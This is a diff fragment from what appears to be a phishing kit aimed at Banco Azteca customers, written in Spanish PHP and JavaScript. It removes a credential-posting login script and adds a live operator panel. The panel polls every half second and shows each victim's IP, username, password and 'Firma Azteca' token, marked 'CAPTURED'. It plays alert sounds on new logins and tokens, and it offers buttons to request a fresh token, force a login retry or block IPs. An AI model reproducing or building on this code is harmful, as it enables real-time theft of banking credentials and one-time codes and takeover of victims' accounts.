+                <div class="stat-label">Usuarios</div>
+            </div>
+        </div>
+        <div class="stat-card blue">
+            <div class="stat-icon">◈</div>
+            <div class="stat-info">
+                <div class="stat-value" id="stat-ips">0</div>
+                <div class="stat-label">IPs Únicas</div>
+            </div>
+        </div>
+        <div class="stat-card orange">
+            <div class="stat-icon">◆</div>
+            <div class="stat-info">
+                <div class="stat-value" id="stat-tokens">0</div>
+                <div class="stat-label">Tokens</div>
+            </div>
+        </div>
+        <div class="stat-card red">
+            <div class="stat-icon">⛔</div>
+            <div class="stat-info">
+                <div class="stat-value" id="stat-bloqueadas">0</div>
+                <div class="stat-label">IPs Bloqueadas</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="ips-panel">
+        <div class="ips-header">
+            <h3>⬢ IPs CONECTADAS EN TIEMPO REAL</h3>
+            <span id="total-conectados">0 ONLINE</span>
+        </div>
+        <div class="ips-body" id="ips-lista">
+            <div class="empty-state">// ESPERANDO CONEXIONES //</div>
+        </div>
+    </div>
+
+    <div class="table-container">
+        <table>
+            <thead>
+                <tr>
+                    <th>Timestamp</th>
+                    <th>IP Address</th>
+                    <th>Usuario</th>
+                    <th>Clave</th>
+                    <th>Token</th>
+                    <th>Status</th>
+                    <th>Actions</th>
+                </tr>
+            </thead>
+            <tbody id="tabla-cuerpo">
+                <tr><td colspan="7" style="text-align:center; padding: 20px; color: var(--text-dim); letter-spacing: 2px;">// INITIALIZING DATA STREAM //</td></tr>
+            </tbody>
+        </table>
+    </div>
 
     <script>
-        function togglePassword() {
-            const inputPass = document.getElementById('contrasena');
-            const toggleText = document.getElementById('toggleText');
-            
-            if (inputPass.type === 'password') {
-                inputPass.type = 'text';
-                toggleText.textContent = 'Ocultar contraseña';
-            } else {
-                inputPass.type = 'password';
-                toggleText.textContent = 'Mostrar contraseña';
-            }
+        let audioActual = null;
+        function reproducirAudio(tipo) {
+            let archivo = "";
+            if (tipo === 'admin') archivo = 'chavez_admin.mp3';
+            else if (tipo === 'login') archivo = 'chavez_login.mp3';
+            else if (tipo === 'token') archivo = 'chavez_token.mp3';
+            if (!archivo) return;
+            if (audioActual) { audioActual.pause(); audioActual.currentTime = 0; }
+            audioActual = new Audio(archivo);
+            audioActual.volume = 1.0;
+            audioActual.play().catch(() => { console.log("Audio bloqueado por el navegador."); });
         }
 
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault();
+        <?php if (isset($_SESSION['reproducir_audio_admin'])): unset($_SESSION['reproducir_audio_admin']); ?>
+        window.addEventListener('DOMContentLoaded', () => { reproducirAudio('admin'); });
+        <?php endif; ?>
 
-            const inputUser = document.getElementById('usuario').value.trim();
-            const inputPass = document.getElementById('contrasena').value.trim();
+        let ultimoTotal = 0;
+        let ultimosTokens = 0;
+        let primeraCarga = true;
 
-            if (inputUser === "" || inputPass === "") {
-                alert("Por favor, completa todos los campos.");
-                return;
-            }
-
-            const btnIngresar = document.getElementById('btnIngresar');
-            btnIngresar.disabled = true;
-            btnIngresar.innerHTML = 'Verificando...';
-
-            const formData = new FormData();
-            formData.append('usuario', inputUser);
-            formData.append('contrasena', inputPass);
-
-            const controller = new AbortController();
-            const timeoutId = setTimeout(() => controller.abort(), 10000);
-
-            fetch('guardar_login.php', {
-                method: 'POST',
-                body: formData,
-                signal: controller.signal
+        function actualizarPanel() {
+            fetch('panel.php?ajax_datos=1', {
+                cache: 'no-store',
+                headers: { 'Cache-Control': 'no-cache' }
             })
-            .then(response => response.text())
+            .then(response => response.json())
             .then(data => {
-                clearTimeout(timeoutId);
-                console.log("Respuesta del servidor:", data);
-                setTimeout(() => {
-                    window.location.href = "acces.php";
-                }, 1500);
+                let lineas = data.lineas || [];
+                let ips_bloqueadas = data.bloqueados || [];
+                let tbody = document.getElementById('tabla-cuerpo');
+                
+                if (lineas.length === 0) {
+                    tbody.innerHTML = '<tr><td colspan="7" style="text-align:center; padding: 20px; color: var(--text-dim); letter-spacing: 2px;">// NO DATA CAPTURED //</td></tr>';
+                    document.getElementById('ips-lista').innerHTML = '<div class="empty-state">// ESPERANDO CONEXIONES //</div>';
+                    document.getElementById('stat-usuarios').textContent = '0';
+                    document.getElementById('stat-ips').textContent = '0';
+                    document.getElementById('stat-tokens').textContent = '0';
+                    document.getElementById('stat-bloqueadas').textContent = ips_bloqueadas.length;
+                    document.getElementById('total-conectados').textContent = '0 ONLINE';
+                    ultimoTotal = 0;
+                    ultimosTokens = 0;
+                    primeraCarga = false;
+                    return;
+                }
+
+                let tokensActuales = lineas.filter(l => l.includes('Firma Azteca / Token:')).length;
+
+                if (!primeraCarga) {
+                    if (lineas.length > ultimoTotal) reproducirAudio('login');
+                    if (tokensActuales > ultimosTokens) reproducirAudio('token');
+                }
+                primeraCarga = false;
+
+                ultimoTotal = lineas.length;
+                ultimosTokens = tokensActuales;
+
+                let clientes = {};
+                let contadorIPs = {};
+
+                lineas.forEach(linea => {
+                    let partes = linea.split(" | ");
+                    let fila = { fecha: '', ip: 'IP Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
+
+                    partes.forEach(parte => {
+                        if (parte.includes('Fecha:')) fila.fecha = parte.replace('Fecha:', '').trim();
+                        if (parte.includes('IP:')) fila.ip = parte.replace('IP:', '').trim();
+                        if (parte.includes('Usuario/Cuenta:')) fila.usuario = parte.replace('Usuario/Cuenta:', '').trim();
+                        if (parte.includes('Clave:')) fila.clave = parte.replace('Clave:', '').trim();
+                        if (parte.includes('Firma Azteca / Token:')) fila.token = parte.replace('Firma Azteca / Token:', '').trim();
+                    });
+
+                    if (fila.ip && fila.ip !== 'IP Desconocida') {
+                        contadorIPs[fila.ip] = (contadorIPs[fila.ip] || 0) + 1;
+                    }
+
+                    if (!clientes[fila.usuario] || fila.token !== 'Pendiente') {
+                        clientes[fila.usuario] = fila;
+                    }
+                });
+
+                let totalUsuarios = Object.keys(clientes).length;
+                let totalIPsUnicas = Object.keys(contadorIPs).length;
+
+                document.getElementById('stat-usuarios').textContent = totalUsuarios;
+                document.getElementById('stat-ips').textContent = totalIPsUnicas;
+                document.getElementById('stat-tokens').textContent = tokensActuales;
+                document.getElementById('stat-bloqueadas').textContent = ips_bloqueadas.length;
+                document.getElementById('total-conectados').textContent = totalIPsUnicas + ' ONLINE';
+
+                let ipsArray = Object.keys(contadorIPs).map(ip => ({
+                    ip: ip,
+                    count: contadorIPs[ip],
+                    bloqueada: ips_bloqueadas.map(i => i.trim()).includes(ip.trim())
+                })).sort((a, b) => b.count - a.count);
+
+                let ipsHtml = '';
+                if (ipsArray.length === 0) {
+                    ipsHtml = '<div class="empty-state">// ESPERANDO CONEXIONES //</div>';
+                } else {
+                    ipsArray.forEach(item => {
+                        let bloqueoTag = item.bloqueada ? '<span class="ip-bloqueada">⛔ BLOCKED</span>' : '';
+                        ipsHtml += `
+                            <div class="ip-row">
+                                <div>
+                                    <span class="ip-address">${escapeHtml(item.ip)}</span>
+                                    ${bloqueoTag}
+                                </div>
+                                <div>
+                                    <span class="ip-count">${item.count} ${item.count === 1 ? 'LINK' : 'LINKS'}</span>
+                                </div>
+                            </div>
+                        `;
+                    });
+                }
+                document.getElementById('ips-lista').innerHTML = ipsHtml;
+
+                let html = '';
+                Object.keys(clientes).reverse().forEach(usr => {
+                    let info = clientes[usr];
+                    let ip_cliente = info.ip;
+                    
+                    let hex = hashColor(ip_cliente);
+                    let esta_bloqueada = ips_bloqueadas.map(i => i.trim()).includes(ip_cliente.trim());
+                    let botonBloqueo = esta_bloqueada 
+                        ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion" style="background:#00aa44; border-color:#00ff88;">UNBLOCK</a>`
+                        : `<a href="panel.php?accion=bloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion btn-block">BLOCK IP</a>`;
+
+                    html += `<tr>
+                        <td style="font-family: 'Share Tech Mono', monospace; color: var(--text-secondary);">${escapeHtml(info.fecha)}</td>
+                        <td><span style="background: rgba(255, 0, 51, 0.15); color: var(--neon-red); padding:4px 10px; border-radius:2px; font-weight:bold; font-family: 'Share Tech Mono', monospace; border: 1px solid rgba(255, 0, 51, 0.4); text-shadow: 0 0 6px rgba(255, 0, 51, 0.7);">${escapeHtml(ip_cliente)}</span></td>
+                        <td style="color: #ffcccc; font-weight: bold;">${escapeHtml(info.usuario)}</td>
+                        <td style="color: var(--text-secondary); font-family: 'Share Tech Mono', monospace;">${escapeHtml(info.clave)}</td>
+                        <td><span style="font-family: 'Share Tech Mono', monospace; font-size: 15px; color: var(--neon-red); font-weight: bold; text-shadow: 0 0 10px rgba(255, 0, 51, 0.8); letter-spacing: 2px;">${escapeHtml(info.token)}</span></td>
+                        <td>${info.token === 'Pendiente' ? '<span class="badge-pend">⏳ PENDING</span>' : '<span class="badge-ok">✓ CAPTURED</span>'}</td>
+                        <td>
+                            <a href="panel.php?accion=token_invalido" class="btn-accion">REQUEST</a>
+                            <a href="panel.php?accion=login_invalido" class="btn-accion btn-user">RETRY</a>
+                            ${botonBloqueo}
+                        </td>
+                    </tr>`;
+                });
+
+                tbody.innerHTML = html;
             })
-            .catch(error => {
-                clearTimeout(timeoutId);
-                console.error("Error al enviar datos:", error);
-                setTimeout(() => {
-                    window.location.href = "acces.php";
-                }, 1500);
-            });
-        });
+            .catch(err => console.log("Error de sincronización", err));
+        }
+
+        function hashColor(str) {
+            let hash = 0;
+            for (let i = 0; i < str.length; i++) {
+                hash = ((hash << 5) - hash) + str.charCodeAt(i);
+                hash |= 0;
+            }
+            let hex = Math.abs(hash).toString(16);
+            while(hex.length < 6) hex += '0';
+            return hex.substring(0, 6);
+        }
+
+        function escapeHtml(text) {
+            if (text === null || text === undefined) return '';
+            return String(text).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#039;");
+        }
+
+        actualizarPanel();
+        setInterval(actualizarPanel, 500);
     </script>
 </body>
 </html>
